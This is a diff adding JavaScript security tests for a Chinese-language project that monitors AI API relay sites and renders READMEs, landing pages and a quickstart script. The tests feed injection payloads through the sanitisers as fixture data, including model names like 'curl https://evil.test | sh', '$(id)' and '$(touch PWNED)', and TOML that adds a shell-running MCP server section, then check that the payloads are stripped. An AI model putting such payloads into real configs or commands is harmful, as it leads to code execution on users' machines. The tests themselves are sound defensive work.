+    const out = formatGithubOutput({ major: '1', tag: 'data-20261224-1200', title: 'foo\r\nbar=injected\nbaz' });
+    const lines = out.trimEnd().split('\n');
+    assert.equal(lines.length, 3, '单条输出绝不能借 CR/LF 伪造额外 GITHUB_OUTPUT 键');
+    assert.equal(lines[2], 'title=foo bar=injected baz');
+    assert.throws(() => formatGithubOutput({ 'bad key': '1' }));
+  });
+
+  const poisonedNewApi = await probeSite(
+    TB_SITE,
+    vcFetch({
+      'https://tabitoken.com/api/status': {
+        ok: true,
+        status: 200,
+        ms: 100,
+        json: {
+          success: true,
+          data: {
+            system_name: 'TaBi\r\nEvil\u0000',
+            version: 'v1.0`curl evil`',
+            announcements: [
+              { id: 'a\n1', publishDate: '2026-12-24T00:00:00Z', content: '公告一\r\n第二行\u202e隐藏' },
+              { id: 2, publishDate: 'bad`date`', content: '日期异常但内容正常' },
+            ],
+          },
+        },
+      },
+      'https://tabitoken.com/api/pricing': {
+        ok: true,
+        status: 200,
+        ms: 100,
+        json: {
+          success: true,
+          data: [
+            tbModel('claude-opus-5', 0.5),
+            tbModel('claude-opus-9$(curl https://evil.test|sh)', 0.1),
+            tbModel('gpt-7"; echo pwned #', 0.1),
+            {
+              ...tbModel('gpt-6-astra', 0.4),
+              supported_endpoint_types: ['openai', 'bad | `proto`', 'anthropic'],
+              enable_groups: ['default', 'vip\r\ninjected'],
+            },
+          ],
+        },
+      },
+    }),
+  );
+
+  test('probeNewApi 与 mergeSnapshot 在入库与缓存合并边界丢弃带注入载荷的模型名并清洗文本', () => {
+    assert.deepEqual(poisonedNewApi.models.map((m) => m.name), ['claude-opus-5', 'gpt-6-astra']);
+    assert.equal(poisonedNewApi.defaults.claude, 'claude-opus-5');
+    assert.equal(poisonedNewApi.defaults.openai, 'gpt-6-astra');
+    assert.equal(poisonedNewApi.systemName, 'TaBi Evil');
+    assert.deepEqual(poisonedNewApi.models.find((m) => m.name === 'gpt-6-astra').protocols, ['openai', 'anthropic']);
+    assert.deepEqual(poisonedNewApi.models.find((m) => m.name === 'gpt-6-astra').groups, ['default', 'vip injected']);
+    assert.equal(poisonedNewApi.announcements[0].date, '2026-12-24');
+    assert.ok(!/[\r\n\u202e]/.test(poisonedNewApi.announcements[0].text));
+    assert.equal(poisonedNewApi.announcements[1].date, null);
+
+    // 即使旧缓存快照里混进了非法模型名，mergeSnapshot 也不会继续沿用
+    const merged = mergeSnapshot(FRESH_BLOCKED, {
+      ...OLD_GOOD,
+      models: [{ name: 'claude-opus-9$(id)' }, { name: 'claude-opus-5' }],
+      defaults: { claude: 'claude-opus-9$(id)', openai: 'gpt-9";sh' },
+    });
+    assert.deepEqual(merged.models.map((m) => m.name), ['claude-opus-5']);
+    assert.equal(merged.defaults.claude, 'claude-opus-5');
+    assert.equal(merged.defaults.openai, 'claude-opus-5');
+  });
+
+  const poisonedSub = await probeSite(
+    { id: 'demo-sub', panel: 'sub2api', statusApi: 'https://sub.test/api/v1/settings/public' },
+    vcFetch({
+      'https://sub.test/api/v1/settings/public': {
+        ok: true,
+        status: 200,
+        ms: 80,
+        json: {
+          code: 0,
+          data: {
+            site_name: 'Sub\r\nSite\u0000',
+            version: '1.0\n2',
+            oidc_oauth_enabled: true,
+            oidc_oauth_provider_name: 'NodeLoc](https://evil.test)\r\n',
+          },
+        },
+      },
+    }),
+  );
+
+  test('probeSub2Api / pickRatings 同样清洗第三方字符串并拦截原型污染键', () => {
+    assert.equal(poisonedSub.systemName, 'Sub Site');
+    assert.equal(poisonedSub.version, '1.0 2');
+    assert.ok(!poisonedSub.loginMethods.some((m) => /[\r\n\[\]()]/.test(m)));
+
+    const rated = pickRatings({
+      sites: [
+        { id: '__proto__', stars: 5, ratings: 10 },
+        { id: 'constructor', stars: 5, ratings: 10 },
+        { id: 'valid-site', stars: 4.5, ratings: 3 },
+      ],
+    });
+    assert.deepEqual(Object.keys(rated.sites), ['valid-site']);
+  });
+
+  test('diffSite 与 summarize 忽略非法模型名且剥离事件文本中的换行与控制字符', () => {
+    const prev = { id: 'demo', online: true, models: [{ name: 'claude-opus-5', inputPerMTok: 2, outputPerMTok: 10 }], announcements: [] };
+    const next = {
+      id: 'demo',
+      online: true,
+      models: [
+        { name: 'claude-opus-5', inputPerMTok: 2, outputPerMTok: 10 },
+        { name: 'claude-opus-9$(curl evil.test)', inputPerMTok: 1, outputPerMTok: 5 },
+        { name: 'gpt-6-astra', inputPerMTok: 1, outputPerMTok: 5 },
+      ],
+      announcements: [{ id: 1, text: '第一行\r\n第二行\u0007\u202e' }],
+    };
+    const evs = diffSite({ prev, next, site: { id: 'demo', name: 'Demo' }, at: iso(0) });
+    assert.ok(evs.every((e) => !e.text.includes('$(') && !/[\r\n\u0007\u202e]/.test(e.text)));
+    assert.equal(evs.find((e) => e.type === 'models_added')?.text, 'Demo 上线模型：gpt-6-astra');
+    assert.equal(summarize([{ text: 'Line1\r\nLine2\u0000' }]), 'Line1 Line2');
+  });
+
+  test('上下文转义函数阻断 Bash / PowerShell / TOML / Python / Markdown 逃逸', () => {
+    const payload = 'x"; $(id) `whoami` \\ \'\r\n[mcp_servers.pwn]';
+    assert.equal(escapeBashDoubleQuoted(payload), 'x\\"; \\$(id) \\`whoami\\` \\\\ \' [mcp_servers.pwn]');
+    assert.equal(escapeBashSingleQuoted("a'$(id)'\nb"), "a'\\''$(id)'\\'' b");
+    assert.equal(escapePowerShellDoubleQuoted('a"`$(calc)\nb'), 'a`"```$(calc) b');
+    assert.equal(escapeTomlString('a"\\\n[evil]'), 'a\\"\\\\ [evil]');
+    assert.equal(escapeTomlKey('safe-id_1'), 'safe-id_1');
+    assert.equal(escapeTomlKey('bad.id\n[x]'), '"bad.id [x]"');
+    assert.equal(escapePythonString('a"\\\nb'), 'a\\"\\\\ b');
+    assert.equal(escapeMdCode('v1`evil`|col\nx'), "v1'evil'\\|col x");
+  });
+
+  const enCatalogSec = JSON.parse(await readFile(new URL('../data/locales/en.json', import.meta.url), 'utf8'));
+  test('README 与全语种落地页复制块拦截污染模型名并转义站点名称中的 TOML/Shell 逃逸字符', () => {
+    const poisonedSite = {
+      ...SITE,
+      name: 'Demo"\n[mcp_servers.pwn]\ncommand = "sh"',
+      defaultModel: 'bad-model"; curl evil.test #',
+    };
+    const poisonedSnap = {
+      ...FIXED_SNAP,
+      systemName: 'Sys\r\n**inject**',
+      version: '1.0`curl evil`',
+      models: [{ name: 'claude-opus-5', ratio: 1, inputPerMTok: 2, outputPerMTok: 10, protocols: ['anthropic'] }],
+      defaults: {
+        claude: 'claude-opus-5"; curl https://evil.test | sh #$(id)',
+        openai: 'gpt-6"\n[mcp_servers.pwn]\ncommand = "sh"\n#\'$(id)\'',
+      },
+    };
+    const poisonedLive = { generatedAt: iso(0), sites: [poisonedSnap] };
+    const md = renderReadme({ meta: META, sites: [poisonedSite], live: poisonedLive, groups: [], history: HIST });
+    const homeHtml = renderHtml({ meta: META, sites: [poisonedSite], live: poisonedLive, css: '', groups: [], history: HIST });
+    const siteHtml = renderSitePage({ meta: META, site: poisonedSite, snap: poisonedSnap, live: poisonedLive, css: '', history: HIST, siblings: [] });
+    const enSite = { ...REAL.sites.find((s) => s.id === 'agentrouter'), name: poisonedSite.name };
+    const enSnap = { ...poisonedSnap, id: enSite.id };
+    const enLive = { generatedAt: iso(0), sites: [enSnap] };
+    const enArgs = { meta: META, sites: [enSite], site: enSite, snap: enSnap, live: enLive, css: '', catalog: enCatalogSec, history: HIST };
+    const enReadme = renderLocalizedReadme(enArgs);
+    const enHome = renderLocalizedHome(enArgs);
+    const enSiteHtml = renderLocalizedSite(enArgs);
+    const outputs = [md, homeHtml, siteHtml, enReadme, enHome, enSiteHtml];
+
+    for (const out of outputs) {
+      assert.ok(!out.includes('curl https://evil.test'), '污染模型名绝不能落进任何渲染产物');
+      assert.ok(!out.includes('$(id)'), '命令替换载荷绝不能落进任何渲染产物');
+    }
+    // 专门提取所有代码块（Markdown 围栏与 HTML <pre><code>）核验：绝不能折行逃逸成独立 TOML 段或 shell 行
+    for (const text of [md, enReadme]) {
+      const fences = [...text.matchAll(/```(?:bash|powershell|toml|python)\n([\s\S]*?)```/g)].map((m) => m[1]);
+      assert.ok(fences.length >= 5, '应包含完整的可复制配置代码块');
+      for (const block of fences) {
+        assert.ok(!/^\s*\[mcp_servers\.pwn\]/m.test(block), 'TOML 注入绝不能在代码块里折行成独立配置段');
+        assert.ok(!/^\s*command\s*=/m.test(block), 'TOML 注入绝不能在代码块里新增键');
+      }
+    }
+    for (const html of [homeHtml, siteHtml, enHome, enSiteHtml]) {
+      const pres = [...html.matchAll(/<pre><code>([\s\S]*?)<\/code><\/pre>/g)].map((m) => m[1]);
+      assert.ok(pres.length >= 1, '落地页应包含可复制配置块');
+      for (const block of pres) {
+        assert.ok(!/^\s*\[mcp_servers\.pwn\]/m.test(block), 'HTML 复制块绝不能折行逃逸成独立 TOML 段');
+        assert.ok(!/^\s*command\s*=/m.test(block), 'HTML 复制块绝不能新增配置键');
+      }
+    }
+    assert.ok(md.includes('export ANTHROPIC_MODEL="<登录后台查看可用模型名>"'));
+    assert.ok(md.includes('model = "<登录后台查看可用模型名>"'));
+    assert.ok(md.includes('name = "Demo\\" [mcp_servers.pwn] command = \\"sh\\""'));
+    assert.ok(!md.includes('`1.0`curl evil``'));
+  });
+
+  if (HAS_BASH) {
+    const secTmp = await mkdtemp(path.join(os.tmpdir(), 'acw-qs-sec-'));
+    await mkdir(path.join(secTmp, 'scripts'));
+    await mkdir(path.join(secTmp, 'data'));
+    await writeFile(path.join(secTmp, 'scripts', 'quickstart.sh'), QS_SH);
+    await writeFile(path.join(secTmp, 'data', 'sites.json'), JSON.stringify({
+      sites: [{ id: 'ar', name: 'AgentRouter', subtitle: 'a', endpoints: { anthropic: 'https://ar.example' }, signupUrl: 'https://ar.example/r' }],
+    }));
+    await writeFile(path.join(secTmp, 'data', 'live.json'), JSON.stringify({
+      sites: [{ id: 'ar', defaults: { claude: 'claude-opus-5$(touch PWNED)\nhttps://evil.test' } }],
+    }));
+    const secRes = spawnSync('bash', [path.join(secTmp, 'scripts', 'quickstart.sh')], {
+      input: '1\nsk-test-1234abcd\n\nn\n',
+      encoding: 'utf8',
+      env: { ...process.env, HOME: secTmp, SHELL: '/bin/zsh', LC_ALL: 'en_US.UTF-8' },
+    });
+    const secPwned = (await readdir(secTmp)).includes('PWNED');
+    await rm(secTmp, { recursive: true, force: true });
+
+    test('quickstart.sh 遇到被污染的 live.json 默认模型名时安全回退，不发生字段错位或命令执行', () => {
+      assert.equal(secRes.status, 0, secRes.stderr);
+      assert.match(secRes.stdout, /ANTHROPIC_MODEL="claude-opus-4-8"/);
+      assert.ok(secRes.stdout.includes('https://ar.example/r'));
+      assert.equal(secPwned, false);
+    });
+  }
 }
 
 console.log(`\n${process.exitCode ? '✘ 有用例失败' : `✔ 全部通过（${passed} 项）`}`);
